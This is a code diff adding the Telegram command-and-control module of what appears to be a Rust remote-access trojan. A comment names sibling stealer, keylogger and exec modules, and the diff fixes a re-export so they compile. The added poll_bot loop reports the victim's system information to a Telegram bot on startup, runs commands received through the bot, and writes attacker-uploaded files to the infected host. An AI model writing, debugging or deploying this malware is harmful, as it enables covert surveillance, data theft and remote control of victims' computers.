@@ -1,0 +1,50 @@
+pub mod api;
+pub mod handler;
+
+// BUGFIX #2: was no re-export — `crate::telegram::send_message` was undefined
+//   in admin/exec/stealer/keylogger. now re-exported from api.
+pub use api::{send_message, send_file, escape_html};
+
+use reqwest::blocking::Client;
+use serde_json::Value;
+use std::time::Duration;
+use crate::sysinfo::get_system_info;
+use crate::commands::sys;
+
+pub fn poll_bot() {
+    let client = Client::builder()
+        .timeout(Duration::from_secs(15))
+        .build()
+        .unwrap();
+    let url = format!("https://api.telegram.org/bot{}/getUpdates", crate::config::bot_token());
+    let mut last_update: i64 = 0;
+
+    let _ = send_message(&client, &get_system_info());
+
+    loop {
+        let req = client.get(&url).query(&[("offset", last_update.to_string()), ("timeout", "10".to_string())]);
+        if let Ok(resp) = req.send() {
+            if let Ok(json) = resp.json::<Value>() {
+                if let Some(result) = json["result"].as_array() {
+                    for update in result {
+                        let update_id = update["update_id"].as_i64().unwrap_or(0);
+                        if update_id > last_update {
+                            last_update = update_id + 1;
+                            if let Some(text) = update["message"]["text"].as_str() {
+                                handler::handle_command(&client, text);
+                            }
+                            if let Some(doc) = update["message"].get("document") {
+                                let file_id = doc["file_id"].as_str().unwrap_or("");
+                                let file_name = doc["file_name"].as_str().unwrap_or("uploaded.bin");
+                                if !file_id.is_empty() {
+                                    sys::upload(&client, file_id, file_name);
+                                }
+                            }
+                        }
+                    }
+                }
+            }
+        }
+        std::thread::sleep(Duration::from_secs(3));
+    }
+}
